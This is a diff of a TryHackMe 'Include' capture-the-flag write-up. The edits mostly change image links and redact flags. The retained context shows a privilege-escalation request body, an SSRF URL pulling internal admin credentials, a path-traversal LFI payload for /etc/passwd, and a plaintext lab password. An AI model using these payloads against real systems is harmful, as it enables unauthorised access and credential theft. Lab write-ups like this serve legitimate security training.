@@ -18,9 +18,9 @@ tags:
   - "Caido"
   - "Hydra"
 excerpt: "A medium-rated TryHackMe machine combining Broken Object Property Level Authorization to escalate to admin on a Node.js app, SSRF via the admin settings panel to exfiltrate internal API credentials, LFI on the System Monitoring Portal to extract /etc/passwd, and SSH brute-forcing with Hydra to gain shell access and capture the final flag."
-readTime: "15 min"
 rating: 3.5
 url: "https://asbawy.com/writeups/thm-include"
+description: "TryHackMe Include, step by step: become admin through a weak Node.js profile update, use SSRF to get internal logins, then read files with LFI."
 ---
 
 import { Callout } from "@/components/Callout";
@@ -122,7 +122,7 @@ The scan reveals a Linux machine acting as a mail server and hosting two web app
 
 Browsing to `http://10.113.170.46:4000` presents a login page. The application helpfully tells us we can log in as `guest:guest`:
 
-![Port 4000 login page](https://i.imgur.com/8Jsume1.png)
+![Port 4000 login page](/images/thm-include/8Jsume1.webp)
 
 ```bash
 # Default credentials advertised on the login page
@@ -132,7 +132,7 @@ Password: guest
 
 Port 50000 hosts a **System Monitoring Portal** with its own login form - we'll return to this later once we have credentials.
 
-![Port 50000 System Monitoring Portal](https://i.imgur.com/UuZMkVW.png)
+![Port 50000 System Monitoring Portal](/images/thm-include/UuZMkVW.webp)
 
 ---
 
@@ -146,15 +146,15 @@ After logging in with `guest:guest`, we land on a social activity feed. Taking a
 - `isAdmin: false`
 - Various profile attributes like `age`, `name`, etc.
 
-![Guest login and dashboard](https://i.imgur.com/SHbD3WJ.png)
+![Guest login and dashboard](/images/thm-include/SHbD3WJ.webp)
 
 ### Intercepting Requests with Caido
 
 Opening Caido to inspect how the "Add Activity" feature works, we observe that adding a new activity sends a simple POST request:
 
-![Caido intercepting activity request](https://i.imgur.com/camPtSX.png)
+![Caido intercepting activity request](/images/thm-include/camPtSX.webp)
 
-![hacker true](https://i.imgur.com/sJENmEa.png)
+![hacker true](/images/thm-include/sJENmEa.webp)
 
 The request body is straightforward:
 
@@ -178,7 +178,7 @@ activityType=age&activityName=1000
 
 It works - our age is updated to 1000.
 
-![Age updated via activity feature](https://i.imgur.com/zfow2lI.png)
+![Age updated via activity feature](/images/thm-include/zfow2lI.webp)
 
 <Callout type="warning">
   **Broken Object Property Level Authorization (BOPLA):** The API blindly accepts any property name
@@ -196,7 +196,7 @@ activityType=isAdmin&activityName=true
 
 **We are now admin.** The navigation menu immediately shows new admin-only tabs: `/admin` with sub-pages including `/api` and `/settings`.
 
-![Admin panel accessible after BOPLA escalation](https://i.imgur.com/24U8H43.png)
+![Admin panel accessible after BOPLA escalation](/images/thm-include/24U8H43.webp)
 
 <Callout type="info">
   **BOPLA vs Prototype Pollution:** This vulnerability is distinct from prototype pollution. Here,
@@ -243,7 +243,7 @@ The passwords are redacted in the API documentation - but we now know the exact 
 
 The `/settings` tab contains an **"Update Banner Image URL"** feature - a classic SSRF vector. Instead of providing an image URL, we feed it the internal API endpoint:
 
-![Admin settings with SSRF-vulnerable banner URL input](https://i.imgur.com/BrgqLRc.png)
+![Admin settings with SSRF-vulnerable banner URL input](/images/thm-include/BrgqLRc.webp)
 
 ```text
 http://127.0.0.1:5000/getAllAdmins101099991
@@ -291,9 +291,9 @@ Password: S$9$qk6d#**LQU
 
 We land on the monitoring dashboard - and immediately spot the first flag:
 
-![System Monitoring Portal with Flag 1](https://i.imgur.com/Lmt59Ec.png)
+![System Monitoring Portal with Flag 1](/images/thm-include/Lmt59Ec.webp)
 
-<SpoilerFlag label="Flag 1" flag="THM{!50_55Rf_1S_d_k3Y??!}" />
+<SpoilerFlag label="Flag 1" />
 
 ---
 
@@ -308,7 +308,7 @@ GET /profile.php?img=profile.png HTTP/1.1
 Host: 10.113.170.46:50000
 ```
 
-![Strange profile.php request with img parameter in Caido](https://i.imgur.com/1qdtoiW.png)
+![Strange profile.php request with img parameter in Caido](/images/thm-include/1qdtoiW.webp)
 
 A file inclusion parameter (`img`) loading a local image file - this screams **LFI**.
 
@@ -348,7 +348,7 @@ Confirming the LFI by manually fetching `/etc/passwd`:
 http://10.113.170.46:50000/profile.php?img=....//....//....//....//....//....//etc/passwd
 ```
 
-![/etc/passwd extracted via LFI](https://i.imgur.com/tOpZLvP.png)
+![/etc/passwd extracted via LFI](/images/thm-include/tOpZLvP.webp)
 
 Filtering for users with a login shell reveals five candidates:
 
@@ -415,23 +415,23 @@ find / -type f \( -name "*.txt" -o -name "*.php" -o -name "*.conf" \) 2>/dev/nul
 /usr/src/linux-headers-5.15.0-1053-aws/include/config/auto.conf
 ...
 /var/www/html/dashboard.php
-/var/www/html/505eb0fb8a9f32853b4d955e1f9123ea.txt   ← 🎯
+/var/www/html/<random-name>.txt   ← 🎯
 ```
 
 The flag is hidden in the web root with an MD5-hash filename - intentionally obscured to prevent casual discovery:
 
 ```bash
-joshua@ip-10-113-170-46:~$ cat /var/www/html/505eb0fb8a9f32853b4d955e1f9123ea.txt
+joshua@ip-10-113-170-46:~$ cat /var/www/html/<random-name>.txt
 ```
 
-<SpoilerFlag label="Flag 2 (Root)" flag="THM{505eb0fb8a9f32853b4d955e1f9123ea}" />
+<SpoilerFlag label="Flag 2 (Root)" />
 
 ---
 
 ## References
 
 - [OWASP API3:2023 - Broken Object Property Level Authorization](https://owasp.org/API-Security/editions/2023/en/0xa3-broken-object-property-level-authorization/)
-- [OWASP - Server-Side Request Forgery (SSRF)](https://owasp.org/www-community/attacks/Server-Side_Request_Forgery)
+- [OWASP - Server-Side Request Forgery (SSRF)](https://owasp.org/www-community/attacks/Server_Side_Request_Forgery)
 - [OWASP - Path Traversal / Local File Inclusion](https://owasp.org/www-community/attacks/Path_Traversal)
 - [HackTricks - LFI to RCE Techniques](https://book.hacktricks.xyz/pentesting-web/file-inclusion)
 - [HackTricks - SSRF Bypass Techniques](https://book.hacktricks.xyz/pentesting-web/ssrf-server-side-request-forgery)
